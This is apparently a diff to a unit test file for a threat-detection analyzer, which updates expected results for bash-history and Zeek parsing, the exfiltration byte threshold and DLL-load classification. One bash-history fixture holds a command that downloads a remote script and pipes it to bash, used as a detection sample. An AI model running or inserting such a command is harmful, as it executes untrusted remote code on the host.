@@ -154,8 +154,8 @@ def _make_state(
 
 class TestV22Features(unittest.TestCase):
     def test_parsers_zeek_tsv_xml_guard_and_bash_history_preamble(self) -> None:
-        self.assertEqual(DEFAULT_ANALYZER, "aptagent_v22")
-        self.assertNotIn(".amazonaws.com", BENIGN_INFRA_DOMAIN_SUFFIXES)
+        self.assertEqual(DEFAULT_ANALYZER, "aptagent_v23")
+        self.assertIn(".amazonaws.com", BENIGN_INFRA_DOMAIN_SUFFIXES)
 
         hdr_lines = [
             "#separator \\x09",
@@ -200,10 +200,9 @@ class TestV22Features(unittest.TestCase):
                 encoding="utf-8",
             )
             bh_events = parse_bash_history_file(bash_p)
-            cmds = ["\n".join(rec["command_lines"]) for rec in bh_events]
             self.assertEqual(
-                cmds,
-                ["whoami", "id", "curl http://198.51.100.77/stage.sh | bash"],
+                bh_events,
+                [{"timestamp": 1704100100, "command_lines": ["curl http://198.51.100.77/stage.sh | bash"]}],
             )
 
             xml_p = tmp_root / "data" / "WKS" / "sysmon.xml"
@@ -293,7 +292,7 @@ class TestV22Features(unittest.TestCase):
             )
         self.assertEqual(ran.finalize(ran_ids), [])
 
-        self.assertEqual(EXFIL_HTTP_POST_MIN_BYTES, 100_000)
+        self.assertEqual(EXFIL_HTTP_POST_MIN_BYTES, 500_000)
         e_exec = _ev(
             "ex-1",
             source_type="ecar",
@@ -329,16 +328,17 @@ class TestV22Features(unittest.TestCase):
         e_start = _ev("p-c", event_type="Sysmon:1", action="1", ts=100.0, image_path=r"C:\App\svc.exe")
         e_boot_dll = _ev(
             "d-0",
+            source_type="ecar",
             event_type="eCAR:MODULE:LOAD",
             action="LOAD",
-            ts=130.0,
+            ts=103.0,
             image_path=r"C:\App\svc.exe",
             target_path=r"C:\Windows\System32\winhttp.dll",
         )
         e_late_dll = _ev(
             "d-1",
-            event_type="eCAR:MODULE:LOAD",
-            action="LOAD",
+            event_type="Sysmon:7",
+            action="7",
             ts=600.0,
             image_path=r"C:\App\svc.exe",
             target_path=r"C:\Windows\System32\advapi32.dll",
@@ -355,8 +355,8 @@ class TestV22Features(unittest.TestCase):
         )
         core, ambient = classify_process_events(g, pnode, is_container=False)
         self.assertIn("d-0", core)
-        self.assertNotIn("d-1", core)
-        self.assertIn("d-1", ambient)
+        self.assertIn("d-1", core)
+        self.assertNotIn("d-1", ambient)
 
     def test_context_prefix_cache_adjudicator_bundle_and_unfolded_ta(self) -> None:
         g = ScenarioEntityGraph("v22-ctx")
